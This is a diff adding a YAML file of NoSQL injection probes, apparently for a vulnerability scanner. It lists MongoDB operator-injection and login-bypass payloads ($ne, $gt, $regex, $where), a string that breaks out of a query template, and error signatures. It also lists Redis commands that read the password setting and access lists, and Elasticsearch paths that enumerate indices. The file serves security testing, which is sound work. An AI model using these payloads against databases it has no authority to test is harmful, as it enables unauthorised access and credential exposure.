@@ -1,0 +1,71 @@
+schema_version: "1.0.0"
+updated_at: "2026-12-23"
+description: "Dedicated NoSQL injection and operator manipulation probes (MongoDB, Redis, Elasticsearch/OpenSearch)"
+
+mongodb:
+  operator_injection:
+    - id: "NOSQL-OP-01"
+      description: "Query operator bypass via $ne null comparison"
+      json_payload: {"$ne": "__tirdb_nonexistent_value__"}
+      query_param_payload: "[$ne]=__tirdb_nonexistent_value__"
+    - id: "NOSQL-OP-02"
+      description: "Greater-than empty string operator bypass"
+      json_payload: {"$gt": ""}
+      query_param_payload: "[$gt]="
+    - id: "NOSQL-OP-03"
+      description: "Regex wildcard match operator probe"
+      json_payload: {"$regex": ".*"}
+      query_param_payload: "[$regex]=.*"
+    - id: "NOSQL-OP-04"
+      description: "Field existence probe via $exists"
+      json_payload: {"$exists": true}
+      query_param_payload: "[$exists]=true"
+
+  auth_bypass:
+    - id: "NOSQL-AUTH-01"
+      description: "Authentication bypass with $ne operator on username/password fields"
+      username_payload: {"$ne": "__tirdb_no_user__"}
+      password_payload: {"$ne": "__tirdb_no_pass__"}
+    - id: "NOSQL-AUTH-02"
+      description: "Authentication bypass targeting regex match on admin/user"
+      username_payload: {"$regex": "^admin"}
+      password_payload: {"$gt": ""}
+
+  javascript_where:
+    - id: "NOSQL-JS-01"
+      description: "Non-destructive $where boolean truth differential probe"
+      true_payload: {"$where": "1==1"}
+      false_payload: {"$where": "1==2"}
+    - id: "NOSQL-JS-02"
+      description: "JSON string injection attempting to break unescaped query template"
+      raw_payload: "\", \"$ne\": \"__tirdb_none__\", \"_pad\": \""
+
+  error_signals:
+    - "MongoError"
+    - "MongoServerError"
+    - "CastError"
+    - "unknown operator"
+    - "$where"
+    - "BSON"
+    - "SyntaxError: Unexpected"
+
+redis:
+  command_injection_signals:
+    - "ERR unknown command"
+    - "WRONGTYPE"
+    - "NOAUTH Authentication required"
+  safe_probes:
+    - "PING"
+    - "INFO server"
+    - "CONFIG GET requirepass"
+    - "ACL LIST"
+
+elasticsearch:
+  query_probes:
+    - path: "/_cluster/health"
+      expected_keys: ["cluster_name", "status"]
+    - path: "/_cat/indices?format=json"
+      expected_keys: ["index"]
+    - id: "ES-Painless-01"
+      description: "Lucene query string wildcard probe"
+      payload: "*"
